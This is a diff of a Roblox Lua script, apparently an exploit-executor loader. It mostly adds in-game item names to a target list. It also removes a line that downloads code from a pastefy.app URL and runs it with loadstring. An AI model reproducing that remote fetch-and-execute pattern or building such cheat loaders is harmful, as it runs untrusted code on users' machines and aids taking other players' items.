@@ -190,7 +190,61 @@ local TargetBrainrots = {
     ["Tang Bros"] = true,
     ["X-Mas Spirit"] = true,
     ["Jolly Moby"] = true,
-    ["Krampus"] = true
+    ["Krampus"] = true,
+    ["4th Bros"] = true,
+    ["Bearito Cabinito"] = true,
+    ["1x1x1x1"] = true,
+    ["25"] = true,
+    ["67"] = true,
+    ["Arcadopus"] = true,
+    ["Bananito"] = true,
+    ["Chicleteira Cupideira"] = true,
+    ["Chicleteira Noelteira"] = true,
+    ["Chimnino"] = true,
+    ["Churrito Bunnito"] = true,
+    ["Cigno Fulgoro"] = true,
+    ["Cuadramat and Pakrahmatmamat"] = true,
+    ["Cupid Cupid Sahur"] = true,
+    ["DJ Panda"] = true,
+    ["Donkeyturbo Express"] = true,
+    ["Esok Sekolah"] = true,
+    ["Extinct Matteo"] = true,
+    ["Extinct Tralalero"] = true,
+    ["Frankentteo"] = true,
+    ["Giftini Spyderini"] = true,
+    ["Granny"] = true,
+    ["Jackorilla"] = true,
+    ["Chicleteira Champeona"] = true,
+    ["List List List Sahur"] = true,
+    ["Los Burritos"] = true,
+    ["Los Candies"] = true,
+    ["Los Cupids"] = true,
+    ["Los Mi Gatitos"] = true,
+    ["Los Mobilis"] = true,
+    ["Los Nooo My Hotspotsitos"] = true,
+    ["Los Quesadillas"] = true,
+    ["Los Sweethearts"] = true,
+    ["Naughty Naughty"] = true,
+    ["Noo My Candy"] = true,
+    ["Noo My Eggs"] = true,
+    ["Noo My Gold"] = true,
+    ["Noo My Heart"] = true,
+    ["Noo My Present"] = true,
+    ["Perrito Burrito"] = true,
+    ["Santteo"] = true,
+    ["Snailo Clovero"] = true,
+    ["Spinny Hammy"] = true,
+    ["Spooky and Pumpky"] = true,
+    ["Swag Soda"] = true,
+    ["Trenostruzzo Turbo 4000"] = true,
+    ["Trickolino"] = true,
+    ["Vulturino Skeletono"] = true,
+    ["Yess My Examine"] = true,
+    ["Cangurato Gelato"] = true,
+    ["Keyman"] = true,
+    ["Gingee and Tree"] = true,
+    ["Burrito Bandito"] = true,
+    ["Strawberrita"] = true
 }
 
 local TargetBaseSkins = {
@@ -253,10 +307,6 @@ local TargetGears = {
     ["Skeleton Dragon"] = true,
     ["Flying Bee"] = true
 }
-
-task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
-end)
 
 if getgenv().Chocola_LoaderRunning then return end
 getgenv().Chocola_LoaderRunning = true
